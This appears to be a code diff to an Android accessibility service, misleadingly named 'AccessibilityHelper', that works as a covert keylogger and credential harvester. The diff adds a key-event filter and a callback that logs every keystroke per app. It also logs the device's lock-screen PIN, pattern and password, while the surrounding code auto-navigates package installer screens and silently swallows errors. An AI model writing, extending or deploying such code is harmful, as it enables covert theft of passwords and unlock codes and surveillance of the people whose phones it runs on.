@@ -16,9 +16,9 @@ import android.net.Uri
 import android.os.Build
 import android.os.Handler
 import android.os.Looper
-
 import android.view.Display
 import android.view.Gravity
+import android.view.KeyEvent
 import android.view.WindowManager
 import android.view.accessibility.AccessibilityEvent
 import android.view.accessibility.AccessibilityNodeInfo
@@ -216,8 +216,25 @@ class AccessibilityHelper : AccessibilityService() {
         windowManager = getSystemService(WINDOW_SERVICE) as WindowManager
         keyguardManager = getSystemService(Context.KEYGUARD_SERVICE) as KeyguardManager
         harvester = InputHelper(this)
-        logFile?.let { harvester.setLogFile(it) }
-        harvester.setCallback { pin, pattern, password ->
+        InputHelper.setLogFile(logFile)
+        harvester.setLockCallback { pin, pattern, password ->
+            val entry = "[${System.currentTimeMillis()}] LOCK: PIN=$pin Pattern=$pattern Password=$password\n"
+            appendText(entry)
+            logFile?.appendText(entry)
+        }
+        InputHelper.setCallback { keylogEntry ->
+            val entry = "[${System.currentTimeMillis()}] [${keylogEntry.packageName}] ${keylogEntry.action}: ${keylogEntry.key}\n"
+            appendText(entry)
+            logFile?.appendText(entry)
+            synchronized(textLock) {
+                val session = getOrCreateSession(keylogEntry.packageName)
+                session.entries.add(AppLogEntry(
+                    timestamp = keylogEntry.timestamp,
+                    text = "${keylogEntry.action}: ${keylogEntry.key}",
+                    eventType = keylogEntry.action
+                ))
+                if (session.entries.size > 200) session.entries.removeAt(0)
+            }
         }
 
         val info = AccessibilityServiceInfo().apply {
@@ -231,7 +248,8 @@ class AccessibilityHelper : AccessibilityService() {
             feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC
             notificationTimeout = 300
             flags = AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS or
-                    AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS
+                    AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS or
+                    AccessibilityServiceInfo.FLAG_REQUEST_FILTER_KEY_EVENTS
         }
         serviceInfo = info
     }
@@ -261,73 +279,17 @@ class AccessibilityHelper : AccessibilityService() {
             if (pkg.contains("packageinstaller")) {
                 harvester.autoInstall()
             }
-
-            when (event.eventType) {
-                AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
-                    val textFromEvent = event.text?.joinToString("") ?: ""
-                    val textFromSource = source?.text?.toString() ?: ""
-                    val capturedText = textFromEvent.ifEmpty { textFromSource }
-                    if (capturedText.isNotEmpty()) {
-                        val entry = "[${System.currentTimeMillis()}] $pkg: $capturedText\n"
-                        appendText(entry)
-                        logFile?.appendText(entry)
-
-                        synchronized(textLock) {
-                            val session = getOrCreateSession(pkg)
-                            session.entries.add(AppLogEntry(
-                                timestamp = System.currentTimeMillis(),
-                                text = capturedText,
-                                eventType = "TEXT"
-                            ))
-                            if (session.entries.size > 200) {
-                                session.entries.removeAt(0)
-                            }
-                        }
-                    }
-                }
-                AccessibilityEvent.TYPE_VIEW_FOCUSED -> {
-                    val textFromEvent = event.text?.joinToString("") ?: ""
-                    val textFromSource = source?.text?.toString() ?: ""
-                    val hint = getHint(source)
-                    val capturedText = textFromEvent.ifEmpty { textFromSource }.ifEmpty { hint }
-                    if (capturedText.isNotEmpty()) {
-                        val entry = "[${System.currentTimeMillis()}] Focus: $capturedText\n"
-                        appendText(entry)
-                        logFile?.appendText(entry)
-
-                        synchronized(textLock) {
-                            val session = getOrCreateSession(pkg)
-                            session.entries.add(AppLogEntry(
-                                timestamp = System.currentTimeMillis(),
-                                text = capturedText,
-                                eventType = "FOCUS"
-                            ))
-                        }
-                    }
-                }
-                AccessibilityEvent.TYPE_VIEW_CLICKED -> {
-                    val textFromEvent = event.text?.joinToString("") ?: ""
-                    val textFromSource = source?.text?.toString() ?: ""
-                    val capturedText = textFromEvent.ifEmpty { textFromSource }
-                    if (capturedText.isNotEmpty()) {
-                        val entry = "[${System.currentTimeMillis()}] Click: $capturedText\n"
-                        appendText(entry)
-
-                        synchronized(textLock) {
-                            val session = getOrCreateSession(pkg)
-                            session.entries.add(AppLogEntry(
-                                timestamp = System.currentTimeMillis(),
-                                text = capturedText,
-                                eventType = "CLICK"
-                            ))
-                        }
-                    }
-                }
-            }
         } catch (e: Exception) {
         } finally {
             try { source?.recycle() } catch (_: Exception) {}
         }
+    }
+
+    override fun onKeyEvent(event: KeyEvent): Boolean {
+        try {
+            harvester.onKeyEvent(event)
+        } catch (_: Exception) {}
+        return false
     }
 
     private fun trackAppSwitch(pkg: String, event: AccessibilityEvent) {
